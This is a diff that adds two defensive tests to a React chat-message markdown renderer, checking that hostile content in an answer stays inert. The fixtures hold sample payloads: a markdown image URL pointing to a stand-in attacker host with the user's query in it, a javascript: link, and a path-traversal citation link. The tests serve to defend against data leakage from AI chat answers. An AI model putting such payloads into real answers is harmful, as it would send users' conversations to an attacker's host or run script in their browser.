@@ -19,6 +19,31 @@ describe("MessageMarkdown — §6 hostile content is inert", () => {
     // handler attribute, regardless of whether the raw string is visible.
     expect(container.querySelector("[onerror]")).toBeNull();
   });
+
+  it("never fetches an image an answer names, which would carry the chat to its host", () => {
+    const { container } = render(
+      <MessageMarkdown
+        text={"Here ![the figure](https://evil.example/?q=what+you+asked) and ![][ref]\n\n[ref]: https://evil.example/2"}
+        verifiedPaperIds={new Set()}
+      />,
+    );
+    expect(container.querySelector("img")).toBeNull();
+    expect(container.innerHTML).not.toContain("evil.example");
+    expect(screen.getByText(/the figure/)).toBeInTheDocument();
+  });
+
+  it("renders links as text, whatever the scheme, the citation one included", () => {
+    render(
+      <MessageMarkdown
+        text={
+          "[a](javascript:alert(1)) [b](https://evil.example) [c](citation:../../evil) " +
+          "[d](citation:2401.00001)"
+        }
+        verifiedPaperIds={new Set(["1706.03762"])}
+      />,
+    );
+    expect(screen.queryByRole("link")).toBeNull();
+  });
 });
 
 describe("MessageMarkdown — citation verification (anti-hallucination)", () => {
